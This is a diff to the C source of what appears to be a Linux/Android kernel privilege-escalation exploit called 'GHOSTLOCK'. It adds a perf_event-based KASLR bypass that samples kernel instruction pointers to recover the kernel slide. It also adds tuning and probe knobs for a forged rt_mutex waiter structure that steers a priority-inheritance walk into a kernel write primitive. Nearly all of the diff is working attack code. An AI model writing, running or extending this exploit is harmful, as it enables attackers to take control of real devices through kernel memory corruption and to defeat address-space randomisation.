@@ -1,4 +1,5 @@
 #include "common.h"
+#include <linux/perf_event.h>
 
 #include <sys/socket.h>
 #include <netinet/in.h>
@@ -43,6 +44,8 @@
  * is irrelevant to the stamp. The pselect overlay cannot work on this
  * build (its fd_set window ends above tree_entry). */
 #define STAMP_GSR_WAITER_OFF 0x80
+/* runtime overrides used by the device probes (see docs/OPEN_PROBLEM.md) */
+static int slide_stamp_off = STAMP_GSR_WAITER_OFF;
 #define STAMP_BUF_SZ 264
 #define STAMP_ROUNDS 200000
 
@@ -229,6 +232,136 @@ static uint64_t slide_scan_image_base(void)
     return first;
 }
 
+/* ---------------- perf-based slide (authoritative) ----------------
+ * perf_event_paranoid is -1 on this build, so an unprivileged process can
+ * sample its own kernel time (exclude_user=1) and read the interrupted
+ * kernel PC. Those PCs are LINK + slide + offset with the slide 2MB
+ * aligned, so requiring each PC to fall inside a function that a getpid
+ * loop (plus tick and idle) really executes pins the slide to one
+ * hypothesis: slide_hot[] covers ~9KB of the 25MB .text.
+ * Read-only: no kernel state is touched, so this probe cannot panic. */
+
+/* Link-relative ranges of the functions such a workload executes, from
+ * the shipped vmlinux symbol table. */
+static const uint32_t slide_hot[][2] = {
+    {0x004580, 0x004800},    /* el0_svc */
+    {0x01b824, 0x01b8b4},    /* el0_svc_handler */
+    {0x01b8b4, 0x01ba3c},    /* el0_svc_common */
+    {0x054b54, 0x054b84},    /* __arm64_sys_getpid */
+    {0x07ad54, 0x07af3c},    /* scheduler_tick */
+    {0x009eac, 0x00a094},    /* arch_cpu_idle */
+    {0x010d0ac, 0x010d214},  /* tick_sched_timer */
+    {0x18d7acc, 0x18d8814},  /* __schedule */
+};
+
+static int slide_in_hot(uint64_t off)
+{
+    for (size_t i = 0; i < sizeof(slide_hot) / sizeof(slide_hot[0]); i++)
+        if (off >= slide_hot[i][0] && off < slide_hot[i][1])
+            return 1;
+    return 0;
+}
+
+static int slide_perf_samples(uint64_t *ips, int max)
+{
+    struct perf_event_attr attr;
+    memset(&attr, 0, sizeof(attr));
+    attr.type = PERF_TYPE_SOFTWARE;
+    attr.size = sizeof(attr);
+    attr.config = PERF_COUNT_SW_CPU_CLOCK;
+    attr.sample_period = 20000;
+    attr.sample_type = PERF_SAMPLE_IP;
+    attr.exclude_user = 1;
+    attr.exclude_hv = 1;
+    int fd = (int)syscall(SYS_perf_event_open, &attr, 0, -1, -1, 0);
+    if (fd < 0) {
+        pr_warning("slide perf: open errno=%d\n", errno);
+        return -1;
+    }
+    long pg = sysconf(_SC_PAGESIZE);
+    void *buf = mmap(NULL, (size_t)pg * 9, PROT_READ | PROT_WRITE, MAP_SHARED,
+                     fd, 0);
+    if (buf == MAP_FAILED) {
+        close(fd);
+        return -1;
+    }
+    /* getpid-dominant: the samples then land in the known syscall-path
+     * functions plus the tick and the idle loop. */
+    volatile unsigned long x = 0;
+    for (int i = 0; i < 400000; i++)
+        x += (unsigned long)syscall(SYS_getpid);
+    (void)x;
+    struct perf_event_mmap_page *meta = buf;
+    char *data = (char *)buf + pg;
+    uint64_t head = meta->data_head, tail = 0;
+    int n = 0;
+    while (tail < head && n < max) {
+        struct perf_event_header *h =
+            (void *)(data + (tail % ((uint64_t)pg * 8)));
+        if (h->size == 0 || tail + h->size > head)
+            break;
+        if (h->type == PERF_RECORD_SAMPLE)
+            ips[n++] = *(uint64_t *)((char *)h + sizeof(*h));
+        tail += h->size;
+    }
+    munmap(buf, (size_t)pg * 9);
+    close(fd);
+    return n;
+}
+
+static uint64_t slide_perf_find_slide(void)
+{
+    static uint64_t ips[4096];
+    int n = slide_perf_samples(ips, (int)(sizeof(ips) / sizeof(ips[0])));
+    if (n < 32)
+        return ~0ULL;
+    if (getenv("GHOSTLOCK_DUMP_IPS")) {
+        int fd = open("/data/local/tmp/ips.txt",
+                      O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+        if (fd >= 0) {
+            for (int i = 0; i < n; i++) {
+                char b[32];
+                int l = snprintf(b, sizeof(b), "%016llx\n",
+                                 (unsigned long long)ips[i]);
+                if (write(fd, b, (size_t)l) != l)
+                    break;
+            }
+            close(fd);
+        }
+    }
+    uint64_t best = ~0ULL, second = ~0ULL;
+    int best_hits = -1, second_hits = -1;
+    for (int64_t sl = -0x40000000LL; sl < 0x40000000LL; sl += 0x200000LL) {
+        int hits = 0;
+        for (int i = 0; i < n; i++)
+            if (slide_in_hot(ips[i] - (KIMAGE_TEXT_BASE + (uint64_t)sl)))
+                hits++;
+        if (hits > best_hits) {
+            second_hits = best_hits;
+            second = best;
+            best_hits = hits;
+            best = (uint64_t)sl;
+        } else if (hits > second_hits) {
+            second_hits = hits;
+            second = (uint64_t)sl;
+        }
+    }
+    pr_info("slide perf: samples=%d best=%016llx hits=%d next=%016llx hits=%d\n",
+            n, (unsigned long long)best, best_hits,
+            (unsigned long long)second, second_hits);
+    if (best_hits < n / 4) {
+        pr_warning("slide perf: only %d/%d samples in known functions\n",
+                   best_hits, n);
+        return ~0ULL;
+    }
+    if (second_hits * 4 > best_hits) {
+        pr_warning("slide perf: ambiguous (%d vs %d)\n", best_hits,
+                   second_hits);
+        return ~0ULL;
+    }
+    return best;
+}
+
 static uint64_t slide_oracle_find_slide(void)
 {
     /* Grid-A image-base rule (run-11..13 lessons): probe the +0x2000 page
@@ -352,7 +485,7 @@ static void slide_stamp_build(int k) {
   uint64_t fake_task = mirror + 8;
 
   /* waiter field F lives at gsr + (STAMP_GSR_WAITER_OFF + F) */
-  uint64_t *q = (uint64_t *)(slide_stamp_buf + STAMP_GSR_WAITER_OFF);
+  uint64_t *q = (uint64_t *)(slide_stamp_buf + slide_stamp_off);
   q[0] = leak_p;              /* tree_entry.rb_parent_color = P (W1 value) */
   q[1] = 0;                   /* tree_entry.rb_right = NULL (simple path) */
   q[2] = bootid_data;         /* tree_entry.rb_left = C (W1 target) */
@@ -364,10 +497,27 @@ static void slide_stamp_build(int k) {
   q[8] = 130;                 /* waiter->prio: never equals a nice-class
                                  task prio (120..129) so every fire walks */
   q[9] = 0;                   /* waiter->deadline */
+  if (getenv("GHOSTLOCK_POISON"))
+    q[7] = 0xdead0000ULL;    /* alignment probe: the walk's trylock on
+                              * waiter->lock faults here iff the stamp
+                              * really lands on the lock field */
+  if (getenv("GHOSTLOCK_POISON_TASK"))
+    q[6] = 0xdead0000ULL;    /* probe: step [9] wake_up_process(task)
+                              * faults iff the walk reaches [9] */
 }
 
 static void slide_stamp_prepare(void) {
   memset(slide_stamp_buf, 0, sizeof(slide_stamp_buf));
+  {
+    const char *o = getenv("GHOSTLOCK_OFF");
+    if (o)
+      slide_stamp_off = (int)strtol(o, NULL, 16);
+    if (slide_stamp_off < 0 || slide_stamp_off + 0x50 > STAMP_BUF_SZ) {
+      pr_error("slide stamp off %#x out of range\n", slide_stamp_off);
+      slide_stamp_off = STAMP_GSR_WAITER_OFF;
+    }
+    pr_info("slide stamp off=%#x\n", slide_stamp_off);
+  }
   slide_stamp_build(0);
   pr_info("slide stamp: leak_p=%016llx bootid_data=%016llx task=%016llx "
           "lock=%016llx\n",
@@ -458,6 +608,8 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
         break;
       }
       atomic_store(&slide_fire_k, k);
+      pr_info("slide futex words: wait=%u target=%u chain=%u waiter_tid=%d\n",
+              slide_f_wait, slide_f_pi_target, slide_f_pi_chain, tid);
       /* let the stamper re-plant with this fire's hypothesis, then
        * freeze the copy so the walk reads one consistent field set */
       usleep(10000);
@@ -468,7 +620,10 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
       errno = 0;
       pr_info("slide consumer sched_setattr pre tid=%d nice=0 k=%d\n",
               tid, k);
-      long ret = sched_setattr_tid(tid, 0);
+      /* nice 0 would make task->prio (120) equal the *unstamped*
+       * waiter's recorded prio, so rt_mutex_adjust_pi() would return
+       * early and a missed stamp would look like a clean no-op. */
+      long ret = sched_setattr_tid(tid, 5);
       int saved_errno = errno;
       /* readback BEFORE any other syscall or log write: after a
        * successful W1 the slot stays leaked for the whole boot, so a
@@ -586,12 +741,16 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
    * and panics — the run-#10 crash signature, not an exit-overwrite
    * race. */
   slide_stamp_prepare();
+  /* GHOSTLOCK_NO_STAMP=1: control run without any overlay (the walk then
+   * reads the stale real lock and dies at step [11] iff the task really
+   * holds a dangling pi_blocked_on). */
+  int no_stamp = getenv("GHOSTLOCK_NO_STAMP") != NULL;
   /* plant the waiter fields BEFORE releasing the consumer: rt_mutex_
    * adjust_pi reads waiter->lock up front and the walk re-reads it at
    * step [3]; if the first stamp had not landed yet, the walk would
    * compare a stale real lock against the planted mirror and silently
    * exit — the run-14 attempt-1 no-write signature. */
-  for (int i = 0; i < 64; i++) {
+  for (int i = 0; i < 64 && !no_stamp; i++) {
     slide_stamp_once();
   }
   pr_info("slide stamp loop start rounds=%d\n", STAMP_ROUNDS);
@@ -607,7 +766,13 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
       slide_stamp_halt();
       continue;
     }
-    slide_stamp_once();
+    if (!no_stamp) {
+      slide_stamp_once();
+    } else {
+      /* keep the syscall-rate timing so the consumer's fire window still
+       * lands inside the loop */
+      (void)syscall(SYS_getpid);
+    }
   }
   pr_info("slide stamp loop done\n");
   atomic_store(&slide_consume_go, 0);
@@ -833,7 +998,18 @@ int slide_leak_kernel_base(void) {
   if (slide_leak_from_kallsyms() || slide_leak_from_dmesg()) {
     return 1;
   }
-  slide_slide = slide_oracle_find_slide();
+  {
+    const char *fs = getenv("GHOSTLOCK_SLIDE");
+    if (fs) {
+      slide_slide = (uint64_t)strtoll(fs, NULL, 16);
+      pr_warning("slide forced by env: %016llx\n",
+                 (unsigned long long)slide_slide);
+    } else {
+      slide_slide = slide_perf_find_slide();
+      if (slide_slide == ~0ULL)
+        slide_slide = slide_oracle_find_slide();
+    }
+  }
   if (slide_slide == ~0ULL) {
     /* No verified slide: every planted VA would be garbage and the first
      * erase walk would panic. Fail the stage cleanly instead. */
